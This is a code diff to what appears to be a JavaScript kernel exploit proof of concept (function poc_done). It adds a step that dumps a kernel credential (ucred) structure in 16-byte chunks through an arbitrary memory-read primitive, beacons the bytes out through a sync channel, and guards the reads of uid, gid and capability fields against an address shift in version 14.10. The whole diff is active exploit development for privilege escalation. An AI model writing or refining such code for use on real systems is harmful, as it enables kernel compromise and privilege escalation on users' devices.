@@ -1471,20 +1471,37 @@ function poc_done() {
   }
   if (R === 18) {
     const err = p756ReadErrno(v, q);
+    // 2026-12-20 LNKtwo/.59-bench: DUMP FIRST — the 14.10 ucred layout is read via
+    // the verified cred pointer BEFORE the out-slot reads. The 23:08/23:12/23:17
+    // resets died inside the out-slot reads (the 14.10 field-address shift made
+    // some out targets unmapped). 16-byte sync beacons so partial data survives.
+    if (q.credOk) {
+      for (let doff = 0; doff < 256; doff += 16) {
+        try {
+          const db = read_memory(q.cred + BigInt(doff), 16, 'P756UD' + doff.toString(16));
+          const dh = Array.prototype.map.call(new Uint8Array(db), function (x) { return ('0' + x.toString(16)).slice(-2); }).join('');
+          p756Sync('P756UD' + doff.toString(16), 'off=0x' + doff.toString(16) + '|d=' + dh);
+        } catch (e) { p756Sync('P756UD' + doff.toString(16), 'off=0x' + doff.toString(16) + '|err=' + (e && e.name)); }
+      }
+    }
+    // The out-slot reads are window-guarded: only the targets inside the cred
+    // struct window get read — the shifted targets are skipped and beacont.
+    const inWin = function (a) { try { const A = (typeof a === 'bigint') ? a : BigInt(a); return q.credOk && A >= (q.cred - 0x400n) && A <= (q.cred + 0x400n); } catch (e) { return false; } };
+    const wread = function (addr, tag) { if (!inWin(addr)) { p756Sync(tag, 'skip|out-of-window'); return -1; } try { const b = read_memory(addr, 4, tag); return p756U32(b, 0); } catch (e) { p756Sync(tag, 'err=' + (e && e.name)); return -1; } };
     let uidV = -1, ruidV = -1, svuidV = -1, refV = -1, gidV = -1;
-    try { const b = read_memory(q.out1, 4, 'P756UID'); uidV = p756U32(b, 0); } catch (e) {}
-    try { const b = read_memory(q.out2, 4, 'P756RUID'); ruidV = p756U32(b, 0); } catch (e) {}
-    try { const b = read_memory(q.out3, 4, 'P756SVUID'); svuidV = p756U32(b, 0); } catch (e) {}
-    try { const b = read_memory(q.out4, 4, 'P756REF'); refV = p756U32(b, 0); } catch (e) {}
-    try { const b = read_memory(q.out5, 4, 'P756GID'); gidV = p756U32(b, 0); } catch (e) {}
+    uidV = wread(q.out1, 'P756UID');
+    ruidV = wread(q.out2, 'P756RUID');
+    svuidV = wread(q.out3, 'P756SVUID');
+    refV = wread(q.out4, 'P756REF');
+    gidV = wread(q.out5, 'P756GID');
     let crossVal = -1, capsLo = -1, capsHi = -1, preCred = -1, cross67 = -1;
-    try { const b = read_memory(q.out6, 4, 'P756CROSS'); crossVal = p756U32(b, 0); } catch (e) {}
-    try { const b = read_memory(q.out7, 4, 'P756CAPLO'); capsLo = p756U32(b, 0); } catch (e) {}
-    try { const b = read_memory(q.out8, 4, 'P756CAPHI'); capsHi = p756U32(b, 0); } catch (e) {}
-    try { const b = read_memory(q.out9, 4, 'P756PRECRED'); preCred = p756U32(b, 0); } catch (e) {}
-    try { const b = read_memory(q.out10, 4, 'P756CROSS67'); cross67 = p756U32(b, 0); } catch (e) {}
+    crossVal = wread(q.out6, 'P756CROSS');
+    capsLo = wread(q.out7, 'P756CAPLO');
+    capsHi = wread(q.out8, 'P756CAPHI');
+    preCred = wread(q.out9, 'P756PRECRED');
+    cross67 = wread(q.out10, 'P756CROSS67');
     let capHiSet = -1;
-    try { const b = read_memory(q.out11, 4, 'P756CAPHISET'); capHiSet = p756U32(b, 0); } catch (e) {}
+    capHiSet = wread(q.out11, 'P756CAPHISET');
     q.crossVal = crossVal; q.capsLo = capsLo; q.capsHi = capsHi; q.preCred = preCred; q.cross67 = cross67; q.capHiSet = capHiSet;
     const altUid = rv('altUid'); const svuid48 = rv('svuid48'); const cap62r = rv('fchmodCap62');
     q.altUidRet = altUid; q.svuid48Ret = svuid48; q.cap62Ret = cap62r;
